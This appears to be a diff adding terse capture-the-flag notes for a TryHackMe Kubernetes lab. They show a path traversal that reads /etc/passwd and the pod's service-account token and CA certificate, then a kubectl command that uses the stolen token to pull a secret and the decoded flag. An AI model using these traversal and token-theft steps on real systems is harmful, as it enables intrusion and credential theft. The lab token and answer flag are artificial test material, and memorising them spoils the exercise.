@@ -1,0 +1,44 @@
+THM Island Orchaestration: 
+
+----------------------------------------------------------------------------
+"../../../etc/passwd"
+----------------------------------------------------------------------------
+root:x:0:0:root:/root:/bin/bash 
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh 
+bin:x:2:2:bin:/bin:/bin/sh 
+sys:x:3:3:sys:/dev:/bin/sh 
+sync:x:4:65534:sync:/bin:/bin/sync 
+games:x:5:60:games:/usr/games:/bin/sh 
+man:x:6:12:man:/var/cache/man:/bin/sh 
+lp:x:7:7:lp:/var/spool/lpd:/bin/sh mail:x:8:8:mail:/var/mail:/bin/sh 
+news:x:9:9:news:/var/spool/news:/bin/sh uucp:x:10:10:uucp:/var/spool/uucp:/bin/sh 
+proxy:x:13:13:proxy:/bin:/bin/sh www-data:x:33:33:www-data:/var/www:/bin/sh 
+backup:x:34:34:backup:/var/backups:/bin/sh 
+list:x:38:38:Mailing List Manager:/var/list:/bin/sh 
+irc:x:39:39:ircd:/var/run/ircd:/bin/sh gnats:x:41:41:Gnats Bug-Reporting System 
+(admin):/var/lib/gnats:/bin/sh nobody:x:65534:65534:nobody:/nonexistent:/bin/sh 
+libuuid:x:100:101::/var/lib/libuuid:/bin/sh
+--------------------------------------------------------------------------------
+--------------------------------------------------------------------------------
+/run/secrets/kubernetes.io/serviceaccount/token/
+--------------------------------------------------------------------------------
+eyJhbGciOiJSUzI1NiIsImtpZCI6Im82QU1WNV9qNEIwYlV3YnBGb1NXQ25UeUtmVzNZZXZQZjhPZUtUb21jcjQifQ.eyJhdWQiOlsiaHR0cHM6Ly9rdWJlcm5ldGVzLmRlZmF1bHQuc3ZjLmNsdXN0ZXIubG9jYWwiXSwiZXhwIjoxNjg3OTg4OTk1LCJpYXQiOjE2NTY0NTI5OTUsImlzcyI6Imh0dHBzOi8va3ViZXJuZXRlcy5kZWZhdWx0LnN2Yy5jbHVzdGVyLmxvY2FsIiwia3ViZXJuZXRlcy5pbyI6eyJuYW1lc3BhY2UiOiJkZWZhdWx0IiwicG9kIjp7Im5hbWUiOiJpc2xhbmRzLTc2NTViNzc0OWYtenZxNTIiLCJ1aWQiOiJiMzEwNjkyMS00OTBhLTQ3NjctOGQ1OS03MmY2NjkxYmY5YzAifSwic2VydmljZWFjY291bnQiOnsibmFtZSI6ImlzbGFuZHMiLCJ1aWQiOiI5OTIzOTA1OS00ZjZjLTQwNmItODI5NC01YTU1ZmJjMTQzYjAifSwid2FybmFmdGVyIjoxNjU2NDU2NjAyfSwibmJmIjoxNjU2NDUyOTk1LCJzdWIiOiJzeXN0ZW06c2VydmljZWFjY291bnQ6ZGVmYXVsdDppc2xhbmRzIn0.GlniOn__QxBpkZII0SBQ6Y0fz6NVqoDOu3nbdzVcok1Ow0TSDzAjNLn7seeI3IvlUlt09zsXKVBB4ElZyGID0fBKwuKG53rtKVSPImXH2JXkO5J_gq499cVQmGtif8aKVFpiqI45P7FE3GhqlOsJ1CaxgIOvXbbtgyc_KPFUTJ2DaKJzCFGFcDnaS8DTPZbVqGIgZse-clyFm_fnCm3t6WEdUqC9kQjy7jAJby_DSC-p9Y7GkLPPXAGxfu3PruzLtd0TYL13XgUhaR1b8DwHz6WqmsOkVFGYoZgajhxm5ALAjh-OKWAIyj91pNk3W2t7keI_yRf_sJmLembhnBsTGQ
+
+--------------------------------------------------------------------------------
+---------------------------------------------------------------------------------
+/run/secrets/kubernetes.io/serviceaccount/ca.crt
+--------------------------------------------------------------------------------
+
+-----BEGIN CERTIFICATE----- MIIDBjCCAe6gAwIBAgIBATANBgkqhkiG9w0BAQsFADAVMRMwEQYDVQQDEwptaW5p a3ViZUNBMB4XDTIyMDEwNTIwMTgyM1oXDTMyMDEwNDIwMTgyM1owFTETMBEGA1UE AxMKbWluaWt1YmVDQTCCASIwDQYJKoZIhvcNAQEBBQADggEPADCCAQoCggEBAN1T YzgsOlboYP3wxW+9b0dT2XhSqCJAk4D/IVxFC/sVBTf1mePaqSRyeIsGY1TiOzY1 T1V0CMavDKWhaG8SdnRbPT/pDoVLKv+HFgpurh5m8nTJoEIQIrM30zGzwQ+sVMZJ e5IqqfaHw7eBVBWfex5wmtJ1BhKDUJlG4cNrEDi+z29qD8OZVQxuKsYtvym87SZA UZf6hbsUqIXhP6m1DOJGrTr0hEy6CsfCm78DH6oZtpLzMtRSP1gYDu6KrpyeOWz3 4jdKX+CRmprp/95JSJPbZ9luYpdCjgzAKZkWKgaPnGpoO6TZrTwacjvu0qTFk8cq AxzBkH0huspRGDEIUhcCAwEAAaNhMF8wDgYDVR0PAQH/BAQDAgKkMB0GA1UdJQQW MBQGCCsGAQUFBwMCBggrBgEFBQcDATAPBgNVHRMBAf8EBTADAQH/MB0GA1UdDgQW BBTwCj9T5f5vOQrHkAJ01N5+hYMuEDANBgkqhkiG9w0BAQsFAAOCAQEAb7I4l8LQ ++Xy+Dcvj8YW9GenU3W76no9YbATK/NtqOemru21I8yD42x12UZ7xCovn5ea1MCg tP8y+oSAQdoOt8JO2GrD/7xy64yfLJ5hqYUiJz6BCOF1576kQZI0JwB6XCXSZSwh Jw8dcrsOMQsxOf6QdoyZ2zNUCknMm3hpUEF8xwQmWL7uo+C0EGpSJvlOKHVbZh3e SGKvzvk7GSKTJF5FgI4G8X5/JVmDdN9Mk3kl8PKFNP6SGAIWolFMsA9iCxou1Apa 5zfKX918bnNqKmDFIJOdjadvOl8oNcCg1GaA4htOV+sFk3zxCNNGW3i+c97J1EQm VeBlHLi+W+gtHw== -----END CERTIFICATE-----
+---------------------------------------------------------------------------------
+
+Follow directions from 
+URL=https://phoenixnap.com/kb/kubernetes-secrets
+-------------------------------------------------------------------------------
+
+kubectl --token=${cat token} --server=https://10.10.5.253:8443 --insecure-skip-tls-verify=true get secret flag -o jsonpath='{.data}'
+
+{"flag":"ZmxhZ3swOGJlZDlmYzBiYzZkOTRmZmY5ZTUxZjI5MTU3Nzg0MX0="}
+
+Cyberchef(Decode From Base64) -> "flag{08bed9fc0bc6d94fff9e51f291577841}"
+
